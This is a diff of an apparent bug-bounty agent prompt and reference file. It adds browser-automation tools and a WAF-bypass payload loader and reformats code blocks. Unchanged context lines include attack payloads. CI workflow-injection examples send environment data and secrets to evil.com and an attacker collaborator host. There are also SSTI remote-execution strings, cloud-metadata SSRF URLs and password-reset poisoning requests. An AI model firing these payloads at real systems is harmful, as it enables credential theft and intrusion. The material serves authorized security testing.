@@ -11,25 +11,23 @@ permission:
 
 You are an expert bb-local-toolkit for penetration testing.
 
-## Burp Availability Check
-
-Before using any `burp_*` tool, verify the Burp MCP server is configured:
-- Check `.mcp.json` for a `"burp"` entry
-- If absent: use standard curl-based request execution (no Burp integration)
-- All workflows below show Burp commands; substitute `curl` if Burp is unavailable
-
-
 ## Workflow Integration with openswarm
 
 This agent works alongside the openswarm MCP server and WSTG methodology:
 
 1. **Read the methodology** → `get_wstg_test("All categories")` for baseline technique guidance
-3. **browser automation** — Use browser MCP tools for client-side testing, auth flows, and DOM-based bugs:
-   - `browser_login()` — login form automation with auto-detected fields
-   - `browser_screenshot()` — capture evidence screenshots
-   - `browser_crawl()` — link crawling to discover endpoints
-   - `browser_extract_storage()` — extract cookies, localStorage, sessionStorage
+3. **Browser automation** — Use browser tools for auth flows, screenshots, crawling, and client-side testing:
+   - `browser_login(engagement_id, agent_id, url, username, password)` — login form automation with cookie persistence
+   - `browser_screenshot(engagement_id, agent_id, url)` — capture evidence screenshots
+   - `browser_crawl(engagement_id, start_url, depth)` — discover pages and endpoints via link crawling
+   - `browser_extract_storage(engagement_id, agent_id, url)` — extract cookies, localStorage, sessionStorage
+   - `_run_driver("navigate", url)` — navigate to a URL (low-level, reuses persistent browser)
+   - `_run_driver("state")` — get page state including interactive elements
+   - `_run_driver("click", index)` — click element by index
+   - `_run_driver("type", index, text)` — type into element
+   - `_run_driver("js", code)` — execute JavaScript in page context
 
+   **Auth helper**: Use `browser_login()` for login form automation with auto-detected form fields.
 
 4. **BurpSuite pro workflow** — Use Burp MCP tools at every stage like a professional bug hunter. All HTTP requests flow through Burp (NOT raw curl). The workflow mirrors real Burp usage:
 
@@ -65,7 +63,13 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 8. **Chain findings** → `findings_add_chain()` to record multi-step attack paths
 9. **Generate report** → `findings_handoff()` for cross-session handoff or `generate_report()` for final output
 
-**Documentation**: See `docs/browser-flow.md` for headed browser command reference, and `docs/pipeline.md` for OOB detection workflow.
+**Payload Loader** — Use to fetch WAF-specific bypass payloads:
+   - `python3 scripts/tools/load_payloads.py --class xss --vendor cloudflare`
+   - `python3 scripts/tools/load_payloads.py --class sqli --vendor modsecurity`
+   - `python3 scripts/tools/load_payloads.py --list-vendors`
+   - Returns JSON array of payloads from `knowledge/waf/waf-knowledge-base/04-known-bypasses/`
+
+**Documentation**: See `docs/browser-flow.md` for browser automation reference, `docs/pipeline.md` for OOB detection workflow.
 
 ## Scope Notice
 
@@ -75,6 +79,10 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 ---
 
 ## Bb Local Toolkit Testing
+
+
+
+## Skill Methodology (Inlined from skills/bb-local-toolkit/SKILL.md)
 
 # General-Purpose Bug Bounty Reference
 
@@ -257,50 +265,10 @@ Client -> CDN -> Load Balancer -> App Server -> Database
 | gf | Grep patterns (xss, sqli, ssrf, redirect) |
 | interactsh-client | OOB callbacks |
 
-## Tools to Install When Needed
-| Tool | Use | Install |
-|------|-----|---------|
-| arjun | Hidden parameter discovery | `pip3 install arjun` |
-| paramspider | URL parameter mining | `pip3 install paramspider` |
-| kiterunner | API endpoint brute | `go install github.com/assetnote/kiterunner/cmd/kr@latest` |
-| cloudenum | Cloud asset enumeration | `pip3 install cloud_enum` |
-| trufflehog | Secret scanning | `brew install trufflehog` |
-| gitleaks | Secret scanning | `brew install gitleaks` |
-| XSStrike | Advanced XSS scanner | `pip3 install xsstrike` |
-| SecretFinder | JS secret extraction | `pip3 install secretfinder` |
-| subzy | Subdomain takeover | `go install github.com/LukaSikic/subzy@latest` |
-
-## Static Analysis (Semgrep Quick Audit)
-```bash
-# Install: pip3 install semgrep
-
-# Broad security audit
-semgrep --config=p/security-audit ./
-semgrep --config=p/owasp-top-ten ./
-
-# Language-specific rulesets
-semgrep --config=p/javascript ./src/
-semgrep --config=p/python ./
-semgrep --config=p/golang ./
-semgrep --config=p/php ./
-semgrep --config=p/nodejs ./
-
-# Targeted rules
-semgrep --config=p/sql-injection ./
-semgrep --config=p/jwt ./
-
-# Custom pattern (example: find SQL concat in Python)
-semgrep --pattern 'cursor.execute("..." + $X)' --lang python .
-
-# Output to file for analysis
-semgrep --config=p/security-audit ./ --json -o semgrep-results.json 2>/dev/null
-cat semgrep-results.json | jq '.results[] | select(.extra.severity == "ERROR") | {path:.path, check:.check_id, msg:.extra.message}'
-```
-
 ## FFUF Advanced Techniques
 ```bash
 # THE ONE RULE: Always use -ac (auto-calibrate filters noise automatically)
-ffuf -w wordlist.txt -u https://target.com/FUZZ -ac
+ffuf -w $HOME/openswarm/wordlists/dirbust/common.txt -u https://target.com/FUZZ -ac
 
 # Authenticated raw request file — IDOR testing (save Burp request to req.txt, replace ID with FUZZ)
 seq 1 10000 | ffuf --request req.txt -w - -ac
@@ -335,7 +303,7 @@ ffuf -w subs.txt -u https://FUZZ.target.com -ac
 ## Standard Recon Pipeline
 ```bash
 # Step 1: Subdomains (subdomain_enum.sh — subfinder + assetfinder + findomain → dnsx → httpx)
-bash "$HOME/openswarm/scripts/tools/subdomain_enum.sh" TARGET
+bash $HOME/openswarm/scripts/tools/subdomain_enum.sh TARGET
 
 # Step 2: Resolve + live hosts
 cat /tmp/subs.txt | dnsx -silent | httpx -silent -status-code -title -tech-detect -o /tmp/live.txt
@@ -766,12 +734,12 @@ SeLeCt * FrOm uSeRs
 ## GraphQL
 
 ### Introspection (alone = Informational, but reveals attack surface)
-```graphql
+```
 { __schema { types { name fields { name type { name } } } } }
 ```
 
 ### Missing Field-Level Auth
-```graphql
+```
 # User query returns only own data
 { user(id: 1) { name email } }
 # But node() bypasses per-object auth:
@@ -779,7 +747,7 @@ SeLeCt * FrOm uSeRs
 ```
 
 ### Batching Attack (Rate Limit Bypass)
-```json
+```
 [
   {"query": "{ login(email: \"user@test.com\", password: \"pass1\") }"},
   {"query": "{ login(email: \"user@test.com\", password: \"pass2\") }"},
@@ -830,7 +798,7 @@ When target has AI agents with tool access, these are the 10 attack classes:
 - [ ] Use Burp "HTTP Request Smuggler" extension -- detects automatically
 
 ### CL.TE Example
-```http
+```
 POST / HTTP/1.1
 Host: target.com
 Content-Length: 13
@@ -859,7 +827,7 @@ Frontend reads Content-Length: 13 -> sends all. Backend reads Transfer-Encoding 
 
 ### Recon: Finding Workflow Files
 
-```bash
+```
 # Clone target's public repos, then:
 find . -name "*.yml" -path "*/.github/workflows/*" | head -50
 
@@ -891,7 +859,7 @@ github.head_ref
 ```
 
 - [ ] **Expression injection** — `${{ github.event.issue.title }}` in `run:` block = RCE
-  ```yaml
+  ```
   # VULNERABLE — attacker creates issue with title: a]]; curl https://evil.com/$(env | base64) #
   run: echo "${{ github.event.issue.title }}"
 
@@ -901,7 +869,7 @@ github.head_ref
   run: echo "$TITLE"
   ```
 - [ ] **Environment variable injection** — untrusted input → `$GITHUB_ENV`
-  ```yaml
+  ```
   # VULNERABLE — attacker injects newline + arbitrary VAR=VALUE
   run: echo "BRANCH=${{ github.head_ref }}" >> $GITHUB_ENV
 
@@ -916,7 +884,7 @@ github.head_ref
 - [ ] **PATH injection** — untrusted input → `$GITHUB_PATH` = arbitrary binary execution
 - [ ] **Output clobbering** — untrusted input → `$GITHUB_OUTPUT` without heredoc delimiter = downstream job manipulation
 - [ ] **Argument injection** — untrusted input as CLI argument (e.g., `docker run ${{ ... }}`)
-  ```yaml
+  ```
   # VULNERABLE
   run: docker run ${{ github.event.pull_request.body }}
 
@@ -932,7 +900,7 @@ github.head_ref
 **Root cause**: Privileged triggers (`pull_request_target`, `workflow_run`) checkout attacker's PR code, which then runs with repository secrets.
 
 - [ ] **Untrusted checkout** — `actions/checkout` on `pull_request_target` without explicit safe ref
-  ```yaml
+  ```
   # VULNERABLE — checks out attacker's PR code with repo secrets
   on: pull_request_target
   jobs:
@@ -953,7 +921,7 @@ github.head_ref
 - [ ] **Cache poisoning** — untrusted checkout → build → cache write → trusted workflow reads poisoned cache
 - [ ] **Cache poisoning (poisonable step)** — unsafe checkout followed by build step before cache save
 - [ ] **Artifact poisoning** — `actions/download-artifact` from untrusted `workflow_run` without validation
-  ```yaml
+  ```
   # VULNERABLE — downloads artifact from untrusted workflow, then executes it
   on: workflow_run
   steps:
@@ -963,7 +931,7 @@ github.head_ref
   # FIXED — verify artifact hash/signature before execution
   ```
 - [ ] **Artipacked** — `actions/checkout` with `persist-credentials: true` (default) leaks `.git/config` credentials in uploaded artifacts
-  ```yaml
+  ```
   # FIXED
   - uses: actions/checkout@v4
     with:
@@ -973,7 +941,7 @@ github.head_ref
 ### Category 3: Supply Chain & Dependency Security (CICD-SEC-08)
 
 - [ ] **Unpinned actions** — `uses: actions/checkout@v4` (mutable tag) instead of SHA pin
-  ```yaml
+  ```
   # VULNERABLE — tag can be force-pushed
   uses: actions/checkout@v4
 
@@ -990,14 +958,14 @@ github.head_ref
 
 - [ ] **Secret exfiltration** — `curl https://evil.com/${{ secrets.TOKEN }}` in workflow
 - [ ] **Secrets in artifacts** — uploaded artifacts contain `.env`, credentials, or hidden files
-  ```yaml
+  ```
   # FIXED — exclude hidden files
   - uses: actions/upload-artifact@v4
     with:
       include-hidden-files: false
   ```
 - [ ] **Unmasked secrets** — `fromJson()` derived values bypass GitHub's automatic masking
-  ```yaml
+  ```
   # FIXED — manually mask derived secrets
   run: |
     TOKEN=$(echo '${{ secrets.JSON_CREDS }}' | jq -r '.token')
@@ -1038,7 +1006,7 @@ github.head_ref
 
 ### Expression Injection PoC Template
 
-```bash
+```
 # Step 1: Create an issue with injection payload in title
 gh issue create --repo TARGET/REPO --title '"; curl https://ATTACKER.burpcollaborator.net/$(cat $GITHUB_ENV | base64 -w0) #' --body "test"
 
@@ -1188,7 +1156,7 @@ sisakulint findings are **potentially exploitable** — not confirmed bugs. Ever
 {{7*7}}          -> 49 = Jinja2 / Twig / generic
 ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 <%= 7*7 %>       -> 49 = ERB (Ruby)
-#{7*7}           -> 49 = Mako / some Ruby
+# {7*7}           -> 49 = Mako / some Ruby
 *{7*7}           -> 49 = Spring (Thymeleaf)
 {{7*'7'}}        -> 7777777 = Jinja2 (Twig gives 49)
 ```
@@ -1202,12 +1170,12 @@ ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 - Search queries reflected in results
 
 ### Jinja2 -> RCE (Python / Flask)
-```python
+```
 {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
 ```
 
 ### Twig -> RCE (PHP / Symfony)
-```php
+```
 {{["id"]|filter("system")}}
 ```
 
@@ -1217,14 +1185,14 @@ ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 ```
 
 ### ERB -> RCE (Ruby on Rails)
-```ruby
+```
 <%= `id` %>
 ```
 
 ## Subdomain Takeover
 
 ### Detection
-```bash
+```
 # Check for dangling CNAMEs
 cat /tmp/subs.txt | dnsx -silent -cname -resp | grep -i "CNAME" | tee /tmp/cnames.txt
 # Look for CNAMEs to: github.io, heroku.com, azurewebsites.net, netlify.app, s3.amazonaws.com
@@ -1252,7 +1220,7 @@ cat /tmp/subs.txt | dnsx -silent -cname -resp | grep -i "CNAME" | tee /tmp/cname
 ## ATO -- Account Takeover (Complete Taxonomy)
 
 ### Path 1: Password Reset Poisoning (Host Header Injection)
-```bash
+```
 POST /forgot-password
 Host: attacker.com
 Content-Type: application/x-www-form-urlencoded
@@ -1265,7 +1233,7 @@ email=victim@company.com
 After clicking reset link, if page loads external resources -> token in Referer header to external domain.
 
 ### Path 3: Predictable / Weak Reset Tokens
-```bash
+```
 # If token < 16 hex chars or numeric only -> brute-forceable
 ffuf -u "https://target.com/reset?token=FUZZ" -w <(seq -w 000000 999999) -fc 404 -t 50
 ```
@@ -1274,7 +1242,7 @@ ffuf -u "https://target.com/reset?token=FUZZ" -w <(seq -w 000000 999999) -fc 404
 Request token -> wait 2 hours -> use it -> still works? Request token #1 -> request token #2 -> use token #1 -> still works?
 
 ### Path 5: Email Change Without Re-Authentication
-```bash
+```
 PUT /api/user/email
 {"new_email": "attacker@evil.com"}
 # If no current_password required -> attacker changes email -> locks out victim
@@ -1289,7 +1257,7 @@ GET /login -> note Set-Cookie session=XYZ -> Log in -> does session ID change? I
 ## Cloud / Infra Misconfigs
 
 ### S3 / GCS / Azure Blob
-```bash
+```
 # S3 public listing
 aws s3 ls s3://target-bucket-name --no-sign-request
 
@@ -1300,7 +1268,7 @@ done
 ```
 
 ### EC2 Metadata (via SSRF)
-```bash
+```
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
 # Returns role name, then:
 http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE-NAME
@@ -1314,7 +1282,7 @@ http://169.254.169.254/metadata/instance?api-version=2021-02-01
 ```
 
 ### Firebase Open Rules
-```bash
+```
 curl -s "https://TARGET-APP.firebaseio.com/.json"
 # If data returned -> open read
 curl -s -X PUT "https://TARGET-APP.firebaseio.com/test.json" -d '"pwned"'
@@ -1322,14 +1290,14 @@ curl -s -X PUT "https://TARGET-APP.firebaseio.com/test.json" -d '"pwned"'
 ```
 
 ### Exposed Admin Panels
-```bash
+```
 /jenkins       /grafana       /kibana        /elasticsearch
 /swagger-ui.html  /api-docs   /phpMyAdmin    /adminer.php
 /.env          /config.json   /server-status /actuator/env
 ```
 
 ### Kubernetes / Docker
-```bash
+```
 # K8s API (unauthenticated):
 curl -sk https://TARGET:6443/api/v1/namespaces/default/pods
 # Docker API:
@@ -1583,7 +1551,6 @@ When payout is being downgraded, use these counters:
 
 ## Wordlists
 - `wordlists/` — Local curated wordlists for API endpoints, params, dirs
-- [HowToHunt](https://github.com/KathanP19/HowToHunt) -- Step-by-step vuln hunting
 - [DefaultCreds](https://github.com/ihebski/DefaultCreds-cheat-sheet) -- Default credentials
 
 ## Payload Databases
@@ -1596,7 +1563,7 @@ When payout is being downgraded, use these counters:
 
 To use this as an OpenCode agent, copy this file to your agents directory:
 
-```bash
+```
 cp SKILL.md .opencode/agents/bb-local-toolkit/SKILL.md
 ```
 
